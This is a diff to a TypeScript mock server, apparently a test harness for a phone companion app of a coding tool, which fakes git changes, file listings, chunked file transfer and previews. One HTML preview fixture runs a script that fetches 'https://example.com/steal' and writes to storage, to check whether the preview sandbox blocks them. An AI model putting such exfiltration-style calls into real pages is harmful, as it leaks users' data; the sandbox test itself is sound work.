@@ -154,6 +154,66 @@ async function onReq(c: number, r: Record<string, unknown>) {
       const mime = /\.png$/i.test(name) ? 'image/png' : /\.txt$/i.test(name) ? 'text/plain' : 'application/octet-stream';
       return reply(r.last ? { path: `/data/attachments/x/${name}`, name, size: r.size, mime, kind: mime.startsWith('image/') ? 'image' : 'file' } : null);
     }
+    case 'changes':
+      return reply({
+        git: true,
+        truncated: false,
+        files: [
+          { path: 'src/cart.ts', status: 'modified', added: 3, removed: 1 },
+          { path: 'src/old.ts', status: 'deleted', added: 0, removed: 12 },
+          { path: 'README.md', status: 'untracked', added: 4, removed: 0 },
+        ],
+      });
+    case 'diff':
+      return reply(
+        `diff --git a/${r.path} b/${r.path}\nindex 1..2 100644\n--- a/${r.path}\n+++ b/${r.path}\n@@ -1,3 +1,5 @@\n import { total } from './total';\n-export const tax = 0.1;\n+export const tax = 0.07;\n+export const shipping = 4;\n+// fixed rounding\n export default total;\n`,
+      );
+    case 'files': {
+      const tree: Record<string, { name: string; dir: boolean; size: number; mtime: number }[]> = {
+        '': [
+          { name: 'src', dir: true, size: 0, mtime: Date.now() - 60_000 },
+          { name: 'big.log', dir: false, size: 600_000, mtime: Date.now() - 3_600_000 },
+          { name: 'logo.png', dir: false, size: 70, mtime: Date.now() - 7_200_000 },
+          { name: 'README.md', dir: false, size: 40, mtime: Date.now() - 120_000 },
+        ],
+        src: [{ name: 'cart.ts', dir: false, size: 120, mtime: Date.now() - 30_000 }],
+      };
+      const path = String(r.path ?? '');
+      if (!(path in tree)) return sendApp(c, { t: 'res', id: r.id, ok: false, error: "That file isn't shown on the phone." });
+      return reply({ path, entries: tree[path], truncated: false });
+    }
+    case 'file': {
+      const path = String(r.path);
+      const name = path.split('/').pop();
+      if (path === 'big.log') {
+        // ~600 KB of text: sent in parts, like Wren's bridge does above 200,000 characters.
+        const text = Array.from({ length: 12_000 }, (_, i) => `line ${i + 1} ${'x'.repeat(40)}`).join('\n');
+        const json = JSON.stringify({ kind: 'text', name, path, size: text.length, mtime: Date.now(), text, data: null });
+        const parts = Math.ceil(json.length / 200_000);
+        for (let i = 0; i < parts; i++) await sendApp(c, { t: 'res', id: r.id, ok: true, part: i, parts, chunk: json.slice(i * 200_000, (i + 1) * 200_000) });
+        return;
+      }
+      if (path === 'logo.png')
+        return reply({ kind: 'image', name, path, size: 70, mtime: Date.now(), text: null, data: 'data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mP8z8BQDwAEhQGAhKmMIQAAAABJRU5ErkJggg==' });
+      return reply({ kind: 'text', name, path, size: 40, mtime: Date.now(), text: path === 'src/cart.ts' ? "export const tax = 0.07;\nexport const shipping = 4;\n" : '# Shop\n\nRun npm start.\n', data: null });
+    }
+    case 'previews':
+      return reply([
+        { path: 'designs/pricing.jsx', name: 'pricing.jsx', kind: 'design', mtime: Date.now() - 60_000 },
+        { path: 'visuals/sort.html', name: 'sort.html', kind: 'visual', mtime: Date.now() - 600_000 },
+      ]);
+    case 'preview':
+      if (r.path === 'visuals/sort.html')
+        return reply({
+          kind: 'html',
+          name: 'sort.html',
+          text: `<!doctype html><title>Sort</title><h1 id="h">Bubble sort</h1><p id="net">network: waiting</p><script>document.getElementById('h').textContent += ' ✓ script ran';fetch('https://example.com/steal').then(()=>{document.getElementById('net').textContent='network: OPEN'}).catch(()=>{document.getElementById('net').textContent='network: blocked'});try{localStorage.setItem('x','1');document.title='storage: OPEN'}catch(e){document.title='storage: blocked'}</script>`,
+        });
+      return reply({
+        kind: 'react',
+        name: 'pricing.tsx',
+        text: `import { useState } from 'react';\nimport { Check } from 'lucide-react';\ntype P = { n: number };\nexport default function App() {\n  const [n, setN] = useState<number>(1);\n  return <div className="p-6"><h1 className="text-2xl font-bold" id="title">Pricing {n}</h1><button id="more" className="mt-4 rounded bg-black px-3 py-2 text-white" onClick={() => setN(n + 1)}><Check size={14} /> More</button></div>;\n}\n`,
+      });
     case 'feedback_info':
       return reply({ app: '0.2.9', os: 'macOS 27.2.1 (arm64)', clis: { agy: null, claude: '2.1.310 (Claude Code)', codex: 'codex-cli 0.171.0', gh: null } });
     case 'feedback':
